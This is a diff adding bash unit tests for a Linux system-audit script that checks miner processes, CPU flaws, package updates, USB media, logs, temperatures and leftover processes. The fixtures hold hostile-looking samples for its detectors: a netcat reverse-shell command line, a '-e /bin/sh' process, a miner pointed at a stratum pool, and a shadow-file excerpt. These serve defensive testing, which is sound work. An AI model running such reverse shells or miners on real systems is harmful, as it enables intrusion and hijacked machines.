@@ -299,6 +299,266 @@ assert_eq "open auto-connect profile" "Cafe Free" "$(nm_open_autoconnect "$TMP_D
 assert_false "WPA profile is not open" nm_open_autoconnect "$TMP_DIR/home.nmconnection"
 assert_false "manual open profile is fine" nm_open_autoconnect "$TMP_DIR/manual.nmconnection"
 
+# --- Pre-flight tool registry ------------------------------------------------------------
+bad_entries=""
+for entry in "${AUDIT_TOOLS[@]}"; do
+    IFS='|' read -r t_tool _ _ t_kind t_purpose <<< "$entry"
+    [[ "$(tr -cd '|' <<< "$entry")" == "||||" && -n "$t_tool" && -n "$t_purpose" \
+       && "$t_kind" =~ ^(base|scan|context|loadtest)$ ]] || bad_entries+="${entry}; "
+done
+assert_eq "tool registry entries are well-formed" "" "$bad_entries"
+SAVED_TOOLS=("${AUDIT_TOOLS[@]}")
+SAVED_PKG_MGR=$PKG_MGR
+AUDIT_TOOLS=(
+    "bash|bash|bash|base|shell"
+    "no-such-scanner-x|scan-pkg|scan-rpm|scan|a scanner"
+    "no-such-scanner-y|scan-pkg|scan-rpm|scan|same package"
+    "no-such-tool-z|ctx-pkg|ctx-rpm|context|only when used"
+    "no-such-dnf-tool|-|dnf-only|base|other family"
+)
+PKG_MGR=apt
+preflight_scan
+assert_eq "preflight counts (other family skipped)" "1/4" "${PREFLIGHT_FOUND}/${PREFLIGHT_TOTAL}"
+assert_eq "preflight offers each package once" "scan-pkg" "${PREFLIGHT_INSTALL[*]}"
+assert_eq "preflight missing scanners" "no-such-scanner-x|scan-pkg|a scanner no-such-scanner-y|scan-pkg|same package" "${PREFLIGHT_MISSING_SCAN[*]}"
+assert_eq "preflight optional tools" "no-such-tool-z" "${PREFLIGHT_OPTIONAL[*]}"
+assert_eq "missing tool is not available" "0" "${TOOL_FOUND[no-such-scanner-x]}"
+AUDIT_TOOLS=("${SAVED_TOOLS[@]}")
+PKG_MGR=$SAVED_PKG_MGR
+TOOL_FOUND=()
+assert_eq "install hint (apt)" "apt install --no-install-recommends debsecan lynis" "$(PKG_MGR=apt pkg_install_hint debsecan lynis)"
+SAVED_TTY=$STDOUT_IS_TTY
+STDOUT_IS_TTY=false
+assert_false "no install question without a terminal" ask_yes_no "Install?"
+STDOUT_IS_TTY=$SAVED_TTY
+
+# --- Miner processes ----------------------------------------------------------------------
+fake_proc() {   # fake_proc PID BINARY ARG...: a /proc/PID entry with an exe link and a cmdline
+    local pid=$1 bin=$2
+    shift 2
+    mkdir -p "$TMP_DIR/proc/$pid"
+    [[ -n "$bin" ]] && ln -s "$bin" "$TMP_DIR/proc/$pid/exe"
+    if [[ $# -gt 0 ]]; then printf '%s\0' "$@" > "$TMP_DIR/proc/$pid/cmdline"; else : > "$TMP_DIR/proc/$pid/cmdline"; fi
+}
+fake_proc 101 /home/u/.local/share/claude/versions/2.1 claude --name sysupdate
+fake_proc 102 "/tmp/.x/sysupdate (deleted)" sysupdate
+fake_proc 103 /usr/bin/zsh zsh /home/u/bin/sysupdate
+fake_proc 104 /opt/x/kthreadd2 kthreadd2 -o stratum+tcp://pool.example:3333
+fake_proc 105 ""
+assert_eq "miner processes by binary and pool argument" "$(id -un) 102 /tmp/.x/sysupdate [sysupdate]
+$(id -un) 104 /opt/x/kthreadd2 [kthreadd2 -o stratum+tcp://pool.example:3333]" "$(miner_processes "$TMP_DIR/proc")"
+
+# --- Key and password age ----------------------------------------------------------------
+touch -d '2024-01-10 12:00' "$TMP_DIR/id_test.pub"
+touch -d '2026-03-01 12:00' "$TMP_DIR/id_test"
+assert_eq "key age uses the older .pub time" "$(date -d '2024-01-10 12:00' +%s)" "$(key_created_epoch "$TMP_DIR/id_test")"
+touch -d '2025-05-05 12:00' "$TMP_DIR/id_nopub"
+assert_eq "key age without .pub" "$(date -d '2025-05-05 12:00' +%s)" "$(key_created_epoch "$TMP_DIR/id_nopub")"
+SHADOW_SAMPLE='root:$y$j9T$abc:20000:0:99999:7:::
+alice:$y$j9T$def:20400:0:99999:7:::
+locked:!$y$j9T$ghi:19000:0:99999:7:::
+forced:$y$j9T$jkl:0:0:99999:7:::
+noaging:$y$j9T$mno::0:99999:7:::'
+assert_eq "password ages" "root|2024-10-04|437" "$(password_ages "$SHADOW_SAMPLE" 20437 365)"
+
+# --- Known vulnerabilities ----------------------------------------------------------------
+mkdir -p "$TMP_DIR/vulns"
+printf 'Not affected\n' > "$TMP_DIR/vulns/meltdown"
+printf 'Vulnerable: Clear CPU buffers attempted, no microcode\n' > "$TMP_DIR/vulns/tsa"
+printf 'Mitigation: Retpolines; STIBP: always-on; BHI: Vulnerable\n' > "$TMP_DIR/vulns/spectre_v2"
+printf 'Mitigation: Clear CPU buffers; SMT vulnerable\n' > "$TMP_DIR/vulns/mds"
+printf 'Mitigation: PTE Inversion\n' > "$TMP_DIR/vulns/l1tf"
+printf 'Unknown: Dependent on hypervisor status\n' > "$TMP_DIR/vulns/future_flaw"
+assert_eq "CPU flaw states" "future_flaw|unknown|Unknown: Dependent on hypervisor status
+l1tf|mitigated|Mitigation: PTE Inversion
+mds|partial|Mitigation: Clear CPU buffers; SMT vulnerable
+meltdown|unaffected|Not affected
+spectre_v2|partial|Mitigation: Retpolines; STIBP: always-on; BHI: Vulnerable
+tsa|vulnerable|Vulnerable: Clear CPU buffers attempted, no microcode" "$(cpu_flaw_states "$TMP_DIR/vulns")"
+assert_eq "CPU flaw label" "Transient Scheduler Attacks (CVE-2024-36350, CVE-2024-36357)" "$(cpu_flaw_label tsa)"
+assert_eq "unknown CPU flaw label" "future_flaw" "$(cpu_flaw_label future_flaw)"
+UNCHECKED=$(cpu_flaws_unchecked "$TMP_DIR/vulns")
+assert_eq "flaws an old kernel does not know" "12" "$(count_lines "$UNCHECKED")"
+assert_true "VMScape reported as unchecked" matches '^VMScape \(CVE-2025-40300\)$' "$UNCHECKED"
+assert_false "known flaw is not unchecked" matches '^Transient Scheduler' "$UNCHECKED"
+DEBSECAN_OUT='CVE-2026-0001 libfreerdp3-3
+CVE-2026-0001 libwinpr3-3
+CVE-2026-0002 linux-libc-dev (low urgency)
+CVE-2026-0003 libssl3t64 (fixed)
+CVE-2026-0004 libssl3t64 (fixed, remotely exploitable, high urgency)
+CVE-2026-0005 openssh-client (remotely exploitable, high urgency)
+TEMP-0000000-ABCDEF unknown-binary'
+DEBSECAN_MAP=$'libfreerdp3-3\tfreerdp3\nlibwinpr3-3\tfreerdp3\nlinux-libc-dev\tlinux\nlibssl3t64\topenssl\nopenssh-client\topenssh'
+assert_eq "debsecan digest" "fixed|openssl|2|CVE-2026-0003 CVE-2026-0004
+open|freerdp3|1
+open|linux|1
+open|openssh|1
+open|unknown-binary|1
+total|4|2
+urgent|CVE-2026-0005|openssh" "$(debsecan_digest "$DEBSECAN_OUT" "$DEBSECAN_MAP" | LC_ALL=C sort)"
+
+# --- Package settings --------------------------------------------------------------------
+UU_DUMP='Unattended-Upgrade::Origins-Pattern "";
+Unattended-Upgrade::Origins-Pattern:: "origin=Debian,codename=${distro_codename},label=Debian";
+Unattended-Upgrade::Origins-Pattern:: "origin=Debian,codename=${distro_codename}-security,label=Debian-Security";
+Unattended-Upgrade::Allowed-Origins:: "${distro_id}:${distro_codename}-updates";'
+assert_eq "unattended-upgrades patterns" "origin=Debian,codename=trixie,label=Debian
+origin=Debian,codename=trixie-security,label=Debian-Security
+o=Debian,a=trixie-updates
+o=Debian,n=trixie-updates" "$(uu_patterns Debian trixie <<< "$UU_DUMP")"
+UU_INDEXES='deb.debian.org|Debian|Debian|stable|trixie||main|/l/a_Packages
+deb.debian.org|Debian|Debian|stable-updates|trixie-updates||main|/l/b_Packages
+deb.debian.org|Debian Backports|Debian Backports|stable-backports|trixie-backports|yes|main|/l/c_Packages
+dl.google.com|Google LLC|Google|stable|stable||main|/l/d_Packages'
+assert_eq "repositories outside automatic updates" "deb.debian.org|Debian Backports|Debian Backports|stable-backports|trixie-backports|yes|main|/l/c_Packages
+dl.google.com|Google LLC|Google|stable|stable||main|/l/d_Packages" \
+    "$(uu_uncovered "$(uu_patterns Debian trixie <<< "$UU_DUMP")" "$UU_INDEXES")"
+assert_eq "wildcard origin pattern" "" "$(uu_uncovered 'origin=Google*' 'dl.google.com|Google LLC|Google|stable|stable||main|/x')"
+PKGS_SAMPLE=$'Package: firmware-realtek\nVersion: 2.0\n\nPackage: tzdata\nVersion: 2026b-1\n\nPackage: vim\nVersion: 9.9'
+INSTALLED_SAMPLE=$'firmware-realtek\t2.0\ntzdata\t2026a-1\ncurl\t8.0'
+assert_eq "packages from a normal repository" $'firmware-realtek\ntzdata' "$(installed_from_index "$INSTALLED_SAMPLE" "" <<< "$PKGS_SAMPLE")"
+assert_eq "packages installed from backports" "firmware-realtek" "$(installed_from_index "$INSTALLED_SAMPLE" yes <<< "$PKGS_SAMPLE")"
+assert_eq "pattern without codename" '"origin=Docker,suite=trixie";' "$(uu_pattern_for Docker trixie '')"
+printf 'root_crypt UUID=1 none luks,discard\nhome_crypt UUID=2 none luks\n# x\n' > "$TMP_DIR/crypttab"
+assert_eq "crypttab without discard" "home_crypt" "$(crypttab_without_discard "$TMP_DIR/crypttab")"
+printf 'Listen localhost:631\nListen /run/cups/cups.sock\nPort 631\nListen 192.168.1.5:631\n' > "$TMP_DIR/cupsd.conf"
+assert_eq "CUPS network listeners" $'Port 631\nListen 192.168.1.5:631' "$(cups_network_listeners "$TMP_DIR/cupsd.conf")"
+if command -v python3 > /dev/null; then
+    assert_eq "docker defaults without daemon.json" "json-file||false|false" "$(docker_daemon_settings "$TMP_DIR/none.json")"
+    printf '{"log-driver": "local", "live-restore": true}' > "$TMP_DIR/daemon.json"
+    assert_eq "docker daemon.json" "local||false|true" "$(docker_daemon_settings "$TMP_DIR/daemon.json")"
+    printf '{"log-opts": {' > "$TMP_DIR/bad.json"
+    assert_eq "invalid daemon.json" "ERROR" "$(docker_daemon_settings "$TMP_DIR/bad.json")"
+fi
+SAVED_MODULE_FN=$(declare -f module_available)
+module_available() { [[ "$1" != rds ]]; }
+assert_eq "rare protocol modules" $'sctp\ntipc' "$(rare_modules_enabled $'install dccp /bin/false\nblacklist  sctp_diag')"
+eval "$SAVED_MODULE_FN"
+
+# --- Ports & media ---------------------------------------------------------------------------
+assert_eq "USB keyboard interface" "keyboard" "$(usb_interface_kind 03 01 01)"
+assert_eq "USB storage interface" "storage" "$(usb_interface_kind 08 06 50)"
+assert_eq "USB name without repeated maker" "CHERRY Wireless Device" "$(usb_name CHERRY 'CHERRY Wireless Device')"
+fake_usb() {   # fake_usb DEV VID PID MAKER PRODUCT REMOVABLE IFACE:CLASS:SUB:PROTO...
+    local name=$1 d="$TMP_DIR/usb/$1" i
+    mkdir -p "$d"
+    printf '%s\n' "$2" > "$d/idVendor"; printf '%s\n' "$3" > "$d/idProduct"
+    printf '%s\n' "$4" > "$d/manufacturer"; printf '%s\n' "$5" > "$d/product"
+    printf '480\n' > "$d/speed"; printf '%s\n' "$6" > "$d/removable"
+    shift 6
+    for i in "$@"; do
+        IFS=: read -r n c sc pr <<< "$i"
+        mkdir -p "$d/$name:$n"
+        printf '%s\n' "$c" > "$d/$name:$n/bInterfaceClass"; printf '%s\n' "$sc" > "$d/$name:$n/bInterfaceSubClass"
+        printf '%s\n' "$pr" > "$d/$name:$n/bInterfaceProtocol"
+    done
+}
+fake_usb 3-1 abcd 1234 Evil "Flash Drive" removable 1.0:08:06:50 1.1:03:01:01
+fake_usb 1-3 13d3 56fb Azurewave "Integrated Camera" fixed 1.0:0e:01:00
+mkdir -p "$TMP_DIR/usb/usb1"
+assert_eq "USB device list" "1-3|13d3:56fb|Azurewave Integrated Camera|480|fixed|camera|
+3-1|abcd:1234|Evil Flash Drive|480|removable|storage,keyboard|" "$(usb_devices "$TMP_DIR/usb")"
+USB_LOG='2026-12-12T10:00:00+01:00 a16 kernel: usb 3-1: New USB device found, idVendor=0781, idProduct=55ae, bcdDevice= 1.00
+2026-12-12T10:00:00+01:00 a16 kernel: usb 3-1: Product: SanDisk Extreme
+2026-12-12T10:00:00+01:00 a16 kernel: usb 3-1: Manufacturer: SanDisk
+2026-12-13T09:00:00+01:00 a16 kernel: usb 3-1: New USB device found, idVendor=0781, idProduct=55ae, bcdDevice= 1.00
+2026-12-13T09:00:01+01:00 a16 kernel: usb 3-2: New USB device found, idVendor=046a, idProduct=c131, bcdDevice= 1.01'
+assert_eq "USB history" "0781:55ae|SanDisk Extreme|2026-12-13|2
+046a:c131||2026-12-13|1" "$(usb_history <<< "$USB_LOG")"
+mkdir -p "$TMP_DIR/media/Docs" "$TMP_DIR/media/Drivers" "$TMP_DIR/media/tools"
+touch "$TMP_DIR/media/autorun.inf" "$TMP_DIR/media/Docs.lnk" "$TMP_DIR/media/Docs/report.pdf.exe" \
+      "$TMP_DIR/media/Drivers/setup.exe" "$TMP_DIR/media/tools/run.sh" "$TMP_DIR/media/photo.jpg"
+MEDIA_OUT=$(media_findings "$TMP_DIR/media" | LC_ALL=C sort)
+assert_eq "risky files on media" "autorun|autorun.inf
+disguised|Docs/report.pdf.exe
+program|Drivers/setup.exe
+script|tools/run.sh
+shortcut|Docs.lnk" "$MEDIA_OUT"
+assert_eq "media summary" $'1 program(s) in Drivers\n1 script(s) in tools' "$(media_summary "$MEDIA_OUT")"
+
+# --- Logs --------------------------------------------------------------------------------------
+JOURNAL_SAMPLE='-- Boot abc --
+Dec 15 19:41:59 a16 su[1524]: pam_wtmpdb(su:session): add_entry: Adding an entry did not return SQLITE_DONE: 8
+Dec 15 19:42:04 a16 su[2562]: pam_wtmpdb(su:session): add_entry: Adding an entry did not return SQLITE_DONE: 8
+Dec 15 19:42:05 a16 su[2562]: pam_wtmpdb(su:session): Cannot get ID from open session!
+Dec  5 08:00:00 a16 systemd[1]: Failed to start x.service - X.'
+assert_eq "log sources" "3|su|pam_wtmpdb(su:session): add_entry: Adding an entry did not return SQLITE_DONE: N
+1|systemd|Failed to start x.service - X." "$(log_sources 5 <<< "$JOURNAL_SAMPLE")"
+UFW_SAMPLE='[UFW BLOCK] IN=wlp1s0 OUT= SRC=10.0.0.9 DST=10.0.0.2 PROTO=TCP SPT=40000 DPT=22 WINDOW=64240 RES=0x00 SYN URGP=0
+[UFW BLOCK] IN=wlp1s0 OUT= SRC=10.0.0.9 DST=10.0.0.2 PROTO=TCP SPT=40000 DPT=22 WINDOW=64240 RES=0x00 SYN URGP=0
+[UFW BLOCK] IN=wlp1s0 OUT= SRC=1.2.3.4 DST=10.0.0.2 PROTO=TCP SPT=443 DPT=50000 WINDOW=0 RES=0x00 ACK FIN URGP=0
+[UFW BLOCK] IN=wlp1s0 OUT= SRC=10.0.0.1 DST=224.0.0.1 PROTO=2
+[UFW BLOCK] IN=wlp1s0 OUT= SRC=10.0.0.1 DST=10.0.0.255 PROTO=UDP SPT=5353 DPT=5353 LEN=40'
+assert_eq "firewall block summary" "4|1|22/tcp (2), igmp (1), 5353/udp (1)" "$(firewall_blocks <<< "$UFW_SAMPLE" | sed 's/igmp (1), 5353\/udp (1)/igmp (1), 5353\/udp (1)/')"
+LR_SAMPLE='warning: logrotate in debug mode does nothing except printing debug messages!
+error: error opening state file /var/lib/logrotate/status; assuming empty state: Permission denied
+error: /etc/logrotate.d/foo:3 unknown option '"'"'rotat'"'"' -- ignoring line
+considering log /var/log/apt/history.log
+considering log /var/log/ufw.log'
+assert_eq "logrotate debug report" "error|/etc/logrotate.d/foo:3 unknown option 'rotat' -- ignoring line
+log|/var/log/apt/history.log
+log|/var/log/ufw.log" "$(logrotate_debug_report <<< "$LR_SAMPLE")"
+
+# --- Temperatures ------------------------------------------------------------------------------
+assert_eq "absurd threshold dropped" "" "$(milli_c 65261850)"
+assert_eq "threshold rounded" "84" "$(milli_c 83850)"
+mkdir -p "$TMP_DIR/hwmon/hwmon0" "$TMP_DIR/hwmon/hwmon1"
+printf 'k10temp\n' > "$TMP_DIR/hwmon/hwmon0/name"; printf '46875\n' > "$TMP_DIR/hwmon/hwmon0/temp1_input"; printf 'Tctl\n' > "$TMP_DIR/hwmon/hwmon0/temp1_label"
+printf 'nvme\n' > "$TMP_DIR/hwmon/hwmon1/name"; printf '39850\n' > "$TMP_DIR/hwmon/hwmon1/temp1_input"; printf 'Composite\n' > "$TMP_DIR/hwmon/hwmon1/temp1_label"
+printf '83850\n' > "$TMP_DIR/hwmon/hwmon1/temp1_max"; printf '84850\n' > "$TMP_DIR/hwmon/hwmon1/temp1_crit"
+printf '37850\n' > "$TMP_DIR/hwmon/hwmon1/temp2_input"; printf '65261850\n' > "$TMP_DIR/hwmon/hwmon1/temp2_max"
+assert_eq "hwmon readings" "k10temp|Tctl|47||
+nvme|Composite|40|84|85
+nvme|temp2|38|84|85" "$(hwmon_temps "$TMP_DIR/hwmon")"
+assert_eq "CPU sensor found" "$TMP_DIR/hwmon/hwmon0/temp1_input" "$(cpu_temp_input "$TMP_DIR/hwmon")"
+assert_eq "AMD limit from the CPU class" "$(amd_cpu_limit)" "$(cpu_temp_limit "$TMP_DIR/hwmon/hwmon0/temp1_input")"
+mkdir -p "$TMP_DIR/zones/thermal_zone0" "$TMP_DIR/zones/thermal_zone1" "$TMP_DIR/nohwmon"
+printf 'acpitz\n' > "$TMP_DIR/zones/thermal_zone0/type"
+printf 'cpu-thermal\n' > "$TMP_DIR/zones/thermal_zone1/type"; printf '51000\n' > "$TMP_DIR/zones/thermal_zone1/temp"
+printf 'passive\n' > "$TMP_DIR/zones/thermal_zone1/trip_point_0_type"; printf '80000\n' > "$TMP_DIR/zones/thermal_zone1/trip_point_0_temp"
+printf 'critical\n' > "$TMP_DIR/zones/thermal_zone1/trip_point_1_type"; printf '105000\n' > "$TMP_DIR/zones/thermal_zone1/trip_point_1_temp"
+assert_eq "CPU thermal zone, not the ACPI one" "$TMP_DIR/zones/thermal_zone1/temp" "$(cpu_temp_input "$TMP_DIR/nohwmon" "$TMP_DIR/zones")"
+assert_eq "limit from the critical trip point" "105" "$(cpu_temp_limit "$TMP_DIR/zones/thermal_zone1/temp")"
+assert_eq "no waiting when the CPU is cool" "0" "$(cpu_cool_down "$TMP_DIR/zones/thermal_zone1/temp" 90 60)"
+assert_eq "cool CPU" "ok" "$(temp_state 60 '' '' k10temp)"
+assert_eq "hot CPU (default limits)" "high" "$(temp_state 88 '' '' coretemp)"
+assert_eq "NVMe at its own critical limit" "critical" "$(temp_state 85 84 85 nvme)"
+assert_eq "laptop Ryzen limit" "105" "$(amd_cpu_limit 'AMD Ryzen 5 5600U with Radeon Graphics')"
+assert_eq "Ryzen AI limit" "105" "$(amd_cpu_limit 'AMD Ryzen AI 9 HX 370 w/ Radeon 890M')"
+assert_eq "desktop Ryzen limit" "95" "$(amd_cpu_limit 'AMD Ryzen 5 5600G with Radeon Graphics')"
+assert_eq "desktop Ryzen X limit" "95" "$(amd_cpu_limit 'AMD Ryzen 9 7950X 16-Core Processor')"
+assert_eq "thermal summary" "92|8|3600|3200" "$(thermal_summary '60 80 88 92 91 90' '3700 3700 3700 3700 3200 3200')"
+
+# --- When the CPU load test runs ---------------------------------------------------------------
+thermal_seconds() {   # thermal_seconds QUICK MODE SECONDS ONLY SKIP
+    ( QUICK_MODE=$1 THERMAL_TEST_MODE=$2 THERMAL_TEST_SECONDS=$3 ONLY_SECTIONS=$4 SKIP_SECTIONS=$5
+      resolve_thermal_test; echo "$THERMAL_TEST_SECONDS" )
+}
+assert_eq "load test in a full run" "60" "$(thermal_seconds false auto 0 '' '')"
+assert_eq "no load test in a quick run" "0" "$(thermal_seconds true auto 0 '' '')"
+assert_eq "--thermal-test=120 in a quick run" "120" "$(thermal_seconds true on 120 '' '')"
+assert_eq "--no-thermal-test" "0" "$(thermal_seconds false off 0 '' '')"
+assert_eq "no load test when thermal is not selected" "0" "$(thermal_seconds false auto 0 network '')"
+assert_eq "no load test when thermal is skipped" "0" "$(thermal_seconds false on 60 '' thermal)"
+
+# --- Processes left behind by a section -------------------------------------------------------
+PS_SAMPLE='  100     1 Ss   bash system-audit.sh --quick
+  101   100 S    sleep 30
+  102   100 S    bash -c tee
+  103   102 S    sed -u -r s/x//
+  104   100 SN   unhide quick
+  105   104 SN   unhide-helper
+  106   100 Z    [find] <defunct>
+  107   106 S    orphan-of-zombie
+  108   100 R    ps -eo pid=,ppid=,stat=,args=
+  200     1 S    unrelated'
+PS_OWN='root      100     1 bash system-audit.sh --quick
+root      101   100 sleep 30
+root      102   101 nc -e /bin/sh 10.0.0.1 4444
+evil      300     1 /tmp/system-audit -e /bin/sh'
+assert_eq "own processes dropped by parentage" "evil 300 /tmp/system-audit -e /bin/sh" "$(without_descendants 100 <<< "$PS_OWN")"
+assert_eq "processes a section left running" $'101 sleep 30\n107 orphan-of-zombie' "$(leftover_processes "$PS_SAMPLE" 100 "102 104")"
+
 # --- shellcheck (optional) ---------------------------------------------------------------
 SHELLCHECK=${SHELLCHECK:-$(command -v shellcheck || echo "$HOME/Labolatory/claude/tmp/shellcheck-venv/bin/shellcheck")}
 if [[ -x "$SHELLCHECK" ]]; then
